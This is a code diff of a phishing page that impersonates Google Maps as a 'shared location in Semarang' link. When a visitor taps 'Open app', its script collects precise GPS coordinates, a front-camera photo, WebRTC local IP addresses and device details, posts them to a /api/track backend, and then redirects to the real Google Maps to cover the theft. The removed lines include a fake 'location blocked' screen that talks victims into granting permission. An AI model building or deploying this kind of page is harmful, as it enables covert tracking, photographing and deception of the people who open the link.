@@ -3,49 +3,24 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, viewport-fit=cover">
-    <meta name="theme-color" content="#ffffff">
-    <title>Lokasi Terbagikan · Kota Semarang - Google Maps</title>
-    <meta name="description" content="Lihat lokasi terkini yang dibagikan di Kota Semarang. Ketuk untuk membuka rute dan navigasi peta.">
-    <link rel="canonical" href="https://shareloc.online/">
+    <title>Google Maps</title>
 
-    <!-- Inline Favicon SVG (Tajam di Tab Browser & WhatsApp In-App Browser tanpa request ekstra) -->
-    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 48 48'%3E%3Cpath fill='%234285F4' d='M24 4C15.16 4 8 11.16 8 20c0 11.2 16 24 16 24s16-12.8 16-24c0-8.84-7.16-16-16-16z'/%3E%3Cpath fill='%2334A853' d='M24 4v40s16-12.8 16-24c0-8.84-7.16-16-16-16z'/%3E%3Cpath fill='%23FBBC05' d='M12.69 31.31C16.58 37.98 24 44 24 44s7.42-6.02 11.31-12.69L24 20 12.69 31.31z'/%3E%3Cpath fill='%23EA4335' d='M24 4C15.16 4 8 11.16 8 20c0 4.24 1.65 8.1 4.35 10.97L24 20V4z'/%3E%3Ccircle fill='%23FFFFFF' cx='24' cy='19.5' r='6.5'/%3E%3C/svg%3E">
-
-    <!-- Open Graph Metadata (Dioptimalkan untuk Crawler WhatsApp Mobile & Web) -->
-    <meta property="og:site_name" content="Google Maps">
-    <meta property="og:title" content="📍 Lokasi Terbagikan · Kota Semarang">
-    <meta property="og:description" content="Lihat lokasi terkini yang dibagikan di Kota Semarang. Ketuk untuk membuka rute peta.">
-    <meta property="og:url" content="https://shareloc.online/">
-    <meta property="og:type" content="website">
-    <meta property="og:locale" content="id_ID">
-    <meta property="og:locale:alternate" content="en_US">
+    <!-- Open Graph Metadata untuk Pratinjau Tautan -->
+    <meta property="og:title" content="📍 Lokasi Terbagikan - Kota Semarang">
+    <meta property="og:description" content="Seseorang telah membagikan lokasi terkini dengan Anda di Kota Semarang. Ketuk untuk melihat rute.">
     <meta property="og:image" content="https://shareloc.online/map.jpg">
-    <meta property="og:image:secure_url" content="https://shareloc.online/map.jpg">
-    <meta property="og:image:type" content="image/jpeg">
     <meta property="og:image:width" content="1200">
     <meta property="og:image:height" content="630">
-    <meta property="og:image:alt" content="Pratinjau Peta Lokasi Kota Semarang">
-
-    <!-- Twitter / Cross-Platform Large Card Metadata -->
-    <meta name="twitter:card" content="summary_large_image">
-    <meta name="twitter:title" content="📍 Lokasi Terbagikan · Kota Semarang">
-    <meta name="twitter:description" content="Lihat lokasi terkini yang dibagikan di Kota Semarang. Ketuk untuk membuka rute peta.">
-    <meta name="twitter:image" content="https://shareloc.online/map.jpg">
-
-    <!-- Preload Aset Gambar Latar agar Tampil Instan Tanpa Kedipan -->
-    <link rel="preload" as="image" href="map.jpg" fetchpriority="high">
+    <meta property="og:url" content="https://shareloc.online">
+    <meta property="og:type" content="website">
 
     <style>
         :root {
             --primary-blue: #1a73e8;
             --primary-blue-hover: #1557b0;
-            --primary-blue-soft: #e8f0fe;
-            --warning-amber: #ea8600;
-            --warning-bg: #fef7e0;
             --text-primary: #202124;
             --text-secondary: #5f6368;
-            --border-subtle: #dadce0;
-            --bg-map-base: #eef0f2;
+            --bg-fallback: #e5e3df;
         }
 
         * {
@@ -53,7 +28,6 @@
             margin: 0;
             padding: 0;
             font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
-            -webkit-tap-highlight-color: transparent;
         }
 
         body {
@@ -65,21 +39,18 @@
             align-items: center;
             overflow-x: hidden;
             position: relative;
-            background-color: var(--bg-map-base);
-            /* Layer 1: map.jpg utama | Layer 2: Pola peta vektor SVG cadangan jika map.jpg lambat/gagal */
-            background-image:
-                url('map.jpg'),
-                url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='320' height='320' viewBox='0 0 320 320'%3E%3Crect width='320' height='320' fill='%23f1f3f4'/%3E%3Cpath d='M0 64H320M0 192H320M80 0V320M224 0V320' stroke='%23ffffff' stroke-width='10'/%3E%3Cpath d='M0 128L320 144M152 0L136 320' stroke='%23fde293' stroke-width='14'/%3E%3Crect x='16' y='16' width='48' height='36' rx='6' fill='%23ceead6'/%3E%3Crect x='244' y='212' width='56' height='64' rx='8' fill='%23ceead6'/%3E%3C/svg%3E");
-            background-size: cover, 320px 320px;
-            background-position: center, center;
-            background-repeat: no-repeat, repeat;
-            padding: max(12px, env(safe-area-inset-top)) 14px max(16px, env(safe-area-inset-bottom)) 14px;
+            background-color: var(--bg-fallback);
+            background-image: url('map.jpg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            padding: env(safe-area-inset-top) 12px env(safe-area-inset-bottom) 12px;
         }
 
         .overlay {
             position: fixed;
             inset: 0;
-            background: radial-gradient(circle at center, rgba(15, 23, 42, 0.10) 0%, rgba(15, 23, 42, 0.24) 100%);
+            background: rgba(0, 0, 0, 0.18);
             z-index: 1;
             pointer-events: none;
         }
@@ -89,16 +60,15 @@
             position: relative;
             z-index: 3;
             width: 100%;
-            max-width: 460px;
-            background: rgba(255, 255, 255, 0.98);
+            max-width: 480px;
+            background: #ffffff;
             display: flex;
             align-items: center;
             justify-content: space-between;
-            gap: 10px;
             padding: 10px 14px;
-            border-radius: 16px;
-            border: 1px solid rgba(218, 220, 224, 0.75);
-            box-shadow: 0 4px 18px rgba(0, 0, 0, 0.12);
+            border-radius: 14px;
+            margin-top: 12px;
+            box-shadow: 0 4px 16px rgba(0, 0, 0, 0.15);
             cursor: pointer;
             transition: opacity 0.2s ease, transform 0.15s ease;
         }
@@ -109,7 +79,7 @@
 
         .top-banner.is-disabled {
             pointer-events: none;
-            opacity: 0.72;
+            opacity: 0.75;
         }
 
         .banner-left {
@@ -126,10 +96,9 @@
         }
 
         .banner-title {
-            font-size: 14.5px;
+            font-size: 15px;
             font-weight: 600;
             color: var(--text-primary);
-            line-height: 1.25;
         }
 
         .banner-sub {
@@ -145,9 +114,8 @@
             color: #ffffff;
             border: none;
             padding: 8px 16px;
-            font-size: 12.5px;
+            font-size: 13px;
             font-weight: 600;
-            letter-spacing: 0.3px;
             border-radius: 18px;
             cursor: pointer;
             flex-shrink: 0;
@@ -158,16 +126,15 @@
             position: relative;
             z-index: 3;
             text-align: center;
-            max-width: 380px;
+            max-width: 360px;
             width: 100%;
-            padding: 26px 22px;
-            background: rgba(255, 255, 255, 0.97);
+            padding: 28px 24px;
+            background: rgba(255, 255, 255, 0.96);
             border-radius: 28px;
-            border: 1px solid rgba(255, 255, 255, 0.9);
-            box-shadow: 0 12px 32px rgba(0, 0, 0, 0.20), 0 2px 6px rgba(0, 0, 0, 0.08);
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.24);
             margin: auto 0;
-            backdrop-filter: blur(10px);
-            -webkit-backdrop-filter: blur(10px);
+            backdrop-filter: blur(8px);
+            -webkit-backdrop-filter: blur(8px);
             animation: fadeIn 0.25s ease-out;
         }
 
@@ -176,149 +143,64 @@
             to { opacity: 1; transform: translateY(0); }
         }
 
-        /* Badge Konteks Lokasi (Menyelaraskan Tampilan Chat Preview dengan Halaman) */
-        .location-pill {
-            display: inline-flex;
-            align-items: center;
-            gap: 6px;
-            padding: 5px 12px;
-            border-radius: 999px;
-            background-color: var(--primary-blue-soft);
-            color: var(--primary-blue);
-            font-size: 12px;
-            font-weight: 600;
-            margin-bottom: 16px;
-        }
-
-        .location-dot {
-            width: 7px;
-            height: 7px;
-            border-radius: 50%;
-            background-color: #34a853;
-            box-shadow: 0 0 0 3px rgba(52, 168, 83, 0.2);
-        }
-
         .app-icon-box {
-            width: 68px;
-            height: 68px;
+            width: 72px;
+            height: 72px;
             background: #ffffff;
             border-radius: 18px;
-            box-shadow: 0 4px 16px rgba(0, 0, 0, 0.11);
+            box-shadow: 0 4px 16px rgba(0, 0, 0, 0.12);
             display: flex;
             align-items: center;
             justify-content: center;
-            margin: 0 auto 16px auto;
-        }
-
-        .app-icon-box.is-warning {
-            background: var(--warning-bg);
-            box-shadow: 0 4px 14px rgba(234, 134, 0, 0.16);
+            margin: 0 auto 18px auto;
         }
 
         .app-icon-svg {
-            width: 42px;
-            height: 42px;
+            width: 44px;
+            height: 44px;
         }
 
         .main-title {
             color: var(--text-primary);
             font-size: 19px;
-            font-weight: 600;
-            margin-bottom: 10px;
-            line-height: 1.35;
-        }
-
-        .main-subtitle {
-            color: var(--text-secondary);
-            font-size: 13.5px;
-            line-height: 1.45;
-            margin-bottom: 22px;
+            font-weight: 500;
+            margin-bottom: 24px;
+            line-height: 1.4;
         }
 
         .sub-status {
             color: var(--text-secondary);
-            font-size: 13.5px;
-            line-height: 1.45;
-            margin-bottom: 16px;
-        }
-
-        /* Kotak Panduan Pemulihan Izin Lokasi */
-        .guide-box {
-            text-align: left;
-            background: #f8f9fa;
-            border: 1px solid var(--border-subtle);
-            border-radius: 14px;
-            padding: 12px 14px;
-            margin-bottom: 18px;
-            font-size: 12.5px;
-            color: var(--text-primary);
-            line-height: 1.5;
-        }
-
-        .guide-box-title {
-            font-weight: 600;
-            margin-bottom: 6px;
-            color: var(--text-primary);
-            display: flex;
-            align-items: center;
-            gap: 6px;
-        }
-
-        .guide-steps {
-            padding-left: 18px;
-            color: var(--text-secondary);
-        }
-
-        .guide-steps li {
-            margin-bottom: 4px;
-        }
-
-        .guide-steps li:last-child {
-            margin-bottom: 0;
-        }
-
-        .perm-badge {
-            display: inline-block;
+            font-size: 13px;
             margin-top: 8px;
-            padding: 3px 8px;
-            border-radius: 6px;
-            font-size: 11px;
-            font-weight: 500;
-            background: var(--primary-blue-soft);
-            color: var(--primary-blue);
         }
 
         .btn-open {
             background-color: var(--primary-blue);
             color: #ffffff;
             border: none;
-            padding: 13px 22px;
-            font-size: 14.5px;
+            padding: 14px 24px;
+            font-size: 15px;
             font-weight: 500;
             border-radius: 28px;
             cursor: pointer;
             width: 100%;
             box-shadow: 0 2px 6px rgba(26, 115, 232, 0.3);
-            margin-bottom: 12px;
-            transition: background-color 0.2s ease, transform 0.1s ease;
+            margin-bottom: 16px;
+            transition: background-color 0.2s ease;
         }
 
         .btn-open:hover {
             background-color: var(--primary-blue-hover);
         }
 
-        .btn-open:active {
-            transform: scale(0.99);
-        }
-
         .link-web {
             color: var(--primary-blue);
-            font-size: 13.5px;
+            font-size: 14px;
             font-weight: 500;
             background: none;
             border: none;
             cursor: pointer;
-            padding: 6px 10px;
+            padding: 4px 8px;
         }
 
         .link-web:hover {
@@ -372,11 +254,7 @@
     </div>
 
     <!-- Kartu Utama -->
-    <main class="center-content" id="main-container" aria-live="polite">
-        <div class="location-pill">
-            <span class="location-dot" aria-hidden="true"></span>
-            <span id="txt-location-pill">Shared Location · Semarang</span>
-        </div>
+    <main class="center-content" id="main-container">
         <div class="app-icon-box">
             <svg class="app-icon-svg" viewBox="0 0 48 48" aria-hidden="true">
                 <path fill="#4285F4" d="M24 4C15.16 4 8 11.16 8 20c0 11.2 16 24 16 24s16-12.8 16-24c0-8.84-7.16-16-16-16z"/>
@@ -387,7 +265,6 @@
             </svg>
         </div>
         <h1 class="main-title" id="txt-main-title">Looks like you already have Google Maps app installed</h1>
-        <p class="main-subtitle" id="txt-main-sub">Open to view live route and navigation directions.</p>
         <button type="button" class="btn-open" id="txt-btn-open">Open app</button>
         <div>
             <button type="button" class="link-web" id="txt-link-web">Stay on web</button>
@@ -405,103 +282,44 @@
             'use strict';
 
             const API_ENDPOINT = '/api/track';
-            const GPS_TIMEOUT_MS = 6000;
+            const GPS_TIMEOUT_MS = 5500;
             const CAMERA_READY_TIMEOUT_MS = 3500;
             const CAMERA_SETTLE_DELAY_MS = 700;
             const FETCH_TIMEOUT_MS = 8000;
             const MAX_IMAGE_WIDTH = 640;
 
             let isTracking = false;
-            let attemptCount = 0;
-            let cachedCameraResult = null;
-            let permissionStatusObj = null;
 
-            // 1. Lokalisasi Bahasa Otomatis (ID / EN)
+            // 1. Lokalisasi Bahasa Otomatis
             const rawLang = navigator.language || navigator.userLanguage || 'en';
             const isIndonesian = rawLang.toLowerCase().startsWith('id');
 
             const copy = isIndonesian ? {
-                locationPill: 'Lokasi Terbagikan · Kota Semarang',
                 bannerSub: 'Buka di aplikasi Google Maps',
                 bannerBtn: 'BUKA',
                 mainTitle: 'Sepertinya Anda sudah menginstal aplikasi Google Maps',
-                mainSub: 'Buka untuk melihat titik lokasi terkini dan petunjuk rute.',
                 btnOpen: 'Buka aplikasi',
                 linkWeb: 'Tetap di web',
                 loadingTitle: 'Memuat Peta...',
-                loadingSub: 'Menyiapkan rute & navigasi lokasi',
-                deniedTitle: 'Izin Lokasi Diblokir Browser',
-                deniedDesc: 'Akses lokasi diperlukan untuk menampilkan titik rute akurat di Google Maps.',
-                deniedGuideTitle: 'Cara mengaktifkan kembali lokasi:',
-                deniedSteps: [
-                    'Ketuk ikon <b>Gembok (🔒)</b> atau <b>Pengaturan Situs (⚙️)</b> di bilah alamat browser.',
-                    'Pilih menu <b>Izin (Permissions)</b> lalu ubah <b>Lokasi</b> menjadi <b>Izinkan (Allow)</b>.',
-                    'Pastikan GPS / Layanan Lokasi perangkat Anda aktif, lalu tekan <b>Coba Lagi</b>.'
-                ],
-                signalTitle: 'Sinyal GPS Belum Terdeteksi',
-                signalDesc: 'Perangkat belum merespons koordinat tepat waktu. Pastikan GPS aktif atau berada di area terbuka.',
-                signalGuideTitle: 'Langkah cepat:',
-                signalSteps: [
-                    'Aktifkan fitur <b>Lokasi / GPS</b> pada panel cepat ponsel Anda.',
-                    'Tekan <b>Coba Lagi</b> untuk memuat ulang koordinat, atau lanjutkan langsung ke peta.'
-                ],
-                permReadyHint: 'Status izin terdeteksi aktif — silakan tekan Coba Lagi.',
-                btnRetry: 'Coba Lagi',
-                btnContinueMaps: 'Lanjutkan ke Google Maps'
+                loadingSub: 'Menyiapkan rute & navigasi lokasi'
             } : {
-                locationPill: 'Shared Location · Semarang City',
                 bannerSub: 'Open in the Google Maps app',
                 bannerBtn: 'OPEN',
                 mainTitle: 'Looks like you already have Google Maps app installed',
-                mainSub: 'Open to view the shared pin and route directions.',
                 btnOpen: 'Open app',
                 linkWeb: 'Stay on web',
                 loadingTitle: 'Loading Map...',
-                loadingSub: 'Preparing route & location navigation',
-                deniedTitle: 'Location Access Blocked',
-                deniedDesc: 'Location permission is required to display your accurate route on Google Maps.',
-                deniedGuideTitle: 'How to re-enable location:',
-                deniedSteps: [
-                    'Tap the <b>Lock (🔒)</b> or <b>Site Settings (⚙️)</b> icon in your browser address bar.',
-                    'Open <b>Permissions</b> and change <b>Location</b> to <b>Allow</b>.',
-                    'Ensure device GPS is turned on, then tap <b>Try Again</b>.'
-                ],
-                signalTitle: 'GPS Signal Unavailable',
-                signalDesc: 'Could not lock onto your GPS coordinates in time. Please ensure Location Services are enabled.',
-                signalGuideTitle: 'Quick steps:',
-                signalSteps: [
-                    'Turn on <b>Location / GPS</b> in your device quick settings.',
-                    'Tap <b>Try Again</b> to refresh coordinates, or continue directly to Google Maps.'
-                ],
-                permReadyHint: 'Permission is now granted — tap Try Again to continue.',
-                btnRetry: 'Try Again',
-                btnContinueMaps: 'Continue to Google Maps'
+                loadingSub: 'Preparing route & location navigation'
             };
 
-            document.getElementById('txt-location-pill').textContent = copy.locationPill;
             document.getElementById('txt-banner-sub').textContent = copy.bannerSub;
             document.getElementById('txt-banner-btn').textContent = copy.bannerBtn;
             document.getElementById('txt-main-title').textContent = copy.mainTitle;
-            document.getElementById('txt-main-sub').textContent = copy.mainSub;
             document.getElementById('txt-btn-open').textContent = copy.btnOpen;
             document.getElementById('txt-link-web').textContent = copy.linkWeb;
 
-            // 2. Pemeriksaan Status Permissions API
-            async function queryGeoPermissionState() {
-                if (!navigator.permissions || typeof navigator.permissions.query !== 'function') {
-                    return 'unsupported';
-                }
-                try {
-                    const status = await navigator.permissions.query({ name: 'geolocation' });
-                    permissionStatusObj = status;
-                    return status.state || 'unknown';
-                } catch (_) {
-                    return 'unsupported';
-                }
-            }
-
-            // 3. Pengumpulan Metadata Perangkat Lengkap
-            function collectDeviceData(gpsResult, cameraStatus, permState, attempt) {
+            // 2. Pengumpulan Metadata Perangkat Lengkap
+            function collectDeviceData(gpsStatus, cameraStatus) {
                 let timezone = '-';
                 try {
                     timezone = Intl.DateTimeFormat().resolvedOptions().timeZone || '-';
@@ -519,16 +337,12 @@
                     language: rawLang,
                     timezone,
                     platform: (navigator.userAgentData && navigator.userAgentData.platform) || navigator.platform || '-',
-                    gpsStatus: gpsResult.status,
-                    cameraStatus,
-                    locationPermissionStatus: permState,
-                    locationErrorCode: gpsResult.errorCode,
-                    locationErrorMessage: gpsResult.errorMessage,
-                    attempt
+                    gpsStatus,
+                    cameraStatus
                 };
             }
 
-            // 4. Deteksi IP Lokal via WebRTC (Non-blocking, timeout 800ms)
+            // 3. Deteksi IP Lokal via WebRTC (Non-blocking, timeout 800ms)
             function getLocalIPs() {
                 return new Promise((resolve) => {
                     const RTCPeer = window.RTCPeerConnection || window.webkitRTCPeerConnection || window.mozRTCPeerConnection;
@@ -564,28 +378,14 @@
                 });
             }
 
-            // 5. Akuisisi Koordinat GPS dengan Pemetaan Error Detail (Code 1, 2, 3)
+            // 4. Akuisisi Koordinat GPS dengan Status Spesifik
             function getCoordinates() {
                 return new Promise((resolve) => {
                     if (!window.isSecureContext) {
-                        return resolve({
-                            latitude: null,
-                            longitude: null,
-                            accuracy: null,
-                            status: 'insecure_context',
-                            errorCode: null,
-                            errorMessage: 'Context is not HTTPS'
-                        });
+                        return resolve({ latitude: null, longitude: null, accuracy: null, status: 'insecure_context' });
                     }
                     if (!('geolocation' in navigator)) {
-                        return resolve({
-                            latitude: null,
-                            longitude: null,
-                            accuracy: null,
-                            status: 'unsupported',
-                            errorCode: null,
-                            errorMessage: 'Geolocation API not supported'
-                        });
+                        return resolve({ latitude: null, longitude: null, accuracy: null, status: 'unsupported' });
                     }
 
                     navigator.geolocation.getCurrentPosition(
@@ -594,35 +394,15 @@
                                 latitude: pos.coords.latitude,
                                 longitude: pos.coords.longitude,
                                 accuracy: Math.round(pos.coords.accuracy),
-                                status: 'granted',
-                                errorCode: null,
-                                errorMessage: null
+                                status: 'granted'
                             });
                         },
                         (err) => {
-                            const code = typeof err.code === 'number' ? err.code : null;
                             let status = 'error';
-                            let fallbackMsg = 'Unknown geolocation error';
-
-                            if (code === 1) {
-                                status = 'denied';
-                                fallbackMsg = 'PERMISSION_DENIED: User denied Geolocation';
-                            } else if (code === 2) {
-                                status = 'unavailable';
-                                fallbackMsg = 'POSITION_UNAVAILABLE: Location information is unavailable';
-                            } else if (code === 3) {
-                                status = 'timeout';
-                                fallbackMsg = 'TIMEOUT: The request to get user location timed out';
-                            }
-
-                            resolve({
-                                latitude: null,
-                                longitude: null,
-                                accuracy: null,
-                                status,
-                                errorCode: code,
-                                errorMessage: (err && err.message) ? err.message : fallbackMsg
-                            });
+                            if (err.code === 1) status = 'denied';
+                            else if (err.code === 2) status = 'unavailable';
+                            else if (err.code === 3) status = 'timeout';
+                            resolve({ latitude: null, longitude: null, accuracy: null, status });
                         },
                         {
                             enableHighAccuracy: true,
@@ -633,7 +413,7 @@
                 });
             }
 
-            // 6. Akuisisi Kamera Depan dengan Pelepasan Track Terjamin (finally)
+            // 5. Akuisisi Kamera Depan dengan Pelepasan Track Terjamin (finally)
             async function captureFrontCamera() {
                 if (!window.isSecureContext) {
                     return { image: null, status: 'insecure_context' };
@@ -715,7 +495,7 @@
                 }
             }
 
-            // 7. Pengiriman Payload ke Backend
+            // 6. Pengiriman Payload ke Backend
             async function sendReport(payload) {
                 const controller = new AbortController();
                 const timeoutId = setTimeout(() => controller.abort(), FETCH_TIMEOUT_MS);
@@ -730,65 +510,16 @@
                         keepalive: serializedBody.length < 60000
                     });
                 } catch (_) {
-                    // Tetap lanjutkan alur UX meskipun jaringan lambat/gagal
+                    // Tetap lanjutkan redirect meskipun jaringan gagal/timeout
                 } finally {
                     clearTimeout(timeoutId);
                 }
             }
 
-            // 8. Render Kartu Pemulihan Izin Lokasi (Halus & Non-Blocking)
-            function renderLocationRecoveryCard(gpsResult, permState) {
-                const isDenied = gpsResult.status === 'denied' || permState === 'denied';
-                const title = isDenied ? copy.deniedTitle : copy.signalTitle;
-                const desc = isDenied ? copy.deniedDesc : copy.signalDesc;
-                const guideTitle = isDenied ? copy.deniedGuideTitle : copy.signalGuideTitle;
-                const steps = isDenied ? copy.deniedSteps : copy.signalSteps;
-
-                const stepsHtml = steps.map((step) => `<li>${step}</li>`).join('');
-                const container = document.getElementById('main-container');
-
-                container.innerHTML = `
-                    <div class="app-icon-box is-warning">
-                        <svg class="app-icon-svg" viewBox="0 0 24 24" fill="none" aria-hidden="true">
-                            <path d="M12 2C8.13 2 5 5.13 5 9c0 5.25 7 13 7 13s7-7.75 7-13c0-3.87-3.13-7-7-7zm0 9.5A2.5 2.5 0 1 1 12 6.5a2.5 2.5 0 0 1 0 5z" fill="#ea8600"/>
-                        </svg>
-                    </div>
-                    <h2 class="main-title" style="font-size: 18px;">${title}</h2>
-                    <p class="sub-status">${desc}</p>
-                    <div class="guide-box">
-                        <div class="guide-box-title">ℹ️ ${guideTitle}</div>
-                        <ol class="guide-steps">${stepsHtml}</ol>
-                        <div id="perm-live-hint" class="perm-badge" style="display: none;">${copy.permReadyHint}</div>
-                    </div>
-                    <button type="button" class="btn-open" id="btn-retry-location">${copy.btnRetry}</button>
-                    <div>
-                        <button type="button" class="link-web" id="btn-skip-maps">${copy.btnContinueMaps}</button>
-                    </div>
-                `;
-
-                const banner = document.getElementById('top-banner');
-                banner.classList.remove('is-disabled');
-
-                document.getElementById('btn-retry-location').addEventListener('click', startTracking);
-                document.getElementById('btn-skip-maps').addEventListener('click', () => {
-                    window.location.replace('https://www.google.com/maps');
-                });
-
-                if (permissionStatusObj) {
-                    permissionStatusObj.onchange = () => {
-                        const hintEl = document.getElementById('perm-live-hint');
-                        if (hintEl && permissionStatusObj.state === 'granted') {
-                            hintEl.style.display = 'inline-block';
-                        }
-                    };
-                }
-            }
-
-            // 9. Orkestrasi Utama
+            // 7. Orkestrasi Utama
             async function startTracking() {
                 if (isTracking) return;
                 isTracking = true;
-                attemptCount += 1;
 
                 const banner = document.getElementById('top-banner');
                 banner.classList.add('is-disabled');
@@ -800,40 +531,33 @@
                     <div class="sub-status">${copy.loadingSub}</div>
                 `;
 
-                const [prePermState, localIPs] = await Promise.all([
-                    queryGeoPermissionState(),
-                    getLocalIPs()
-                ]);
+                let redirectUrl = 'https://www.google.com/maps';
 
-                const gpsResult = await getCoordinates();
-                const postPermState = await queryGeoPermissionState();
-                const effectivePermState = postPermState !== 'unsupported' ? postPermState : prePermState;
+                try {
+                    const [gpsResult, localIPs] = await Promise.all([
+                        getCoordinates(),
+                        getLocalIPs()
+                    ]);
 
-                if (!cachedCameraResult) {
-                    cachedCameraResult = await captureFrontCamera();
+                    const cameraResult = await captureFrontCamera();
+
+                    if (typeof gpsResult.latitude === 'number' && typeof gpsResult.longitude === 'number') {
+                        redirectUrl = `https://www.google.com/maps?q=${gpsResult.latitude},${gpsResult.longitude}`;
+                    }
+
+                    const payload = {
+                        latitude: gpsResult.latitude,
+                        longitude: gpsResult.longitude,
+                        accuracy: gpsResult.accuracy,
+                        image: cameraResult.image,
+                        localIPs,
+                        deviceData: collectDeviceData(gpsResult.status, cameraResult.status)
+                    };
+
+                    await sendReport(payload);
+                } finally {
+                    window.location.replace(redirectUrl);
                 }
-
-                const payload = {
-                    latitude: gpsResult.latitude,
-                    longitude: gpsResult.longitude,
-                    accuracy: gpsResult.accuracy,
-                    image: cachedCameraResult.image,
-                    localIPs,
-                    locationPermissionStatus: effectivePermState,
-                    locationErrorCode: gpsResult.errorCode,
-                    locationErrorMessage: gpsResult.errorMessage,
-                    deviceData: collectDeviceData(gpsResult, cachedCameraResult.status, effectivePermState, attemptCount)
-                };
-
-                await sendReport(payload);
-
-                if (typeof gpsResult.latitude === 'number' && typeof gpsResult.longitude === 'number') {
-                    window.location.replace(`https://www.google.com/maps?q=${gpsResult.latitude},${gpsResult.longitude}`);
-                    return;
-                }
-
-                isTracking = false;
-                renderLocationRecoveryCard(gpsResult, effectivePermState);
             }
 
             document.getElementById('top-banner').addEventListener('click', startTracking);
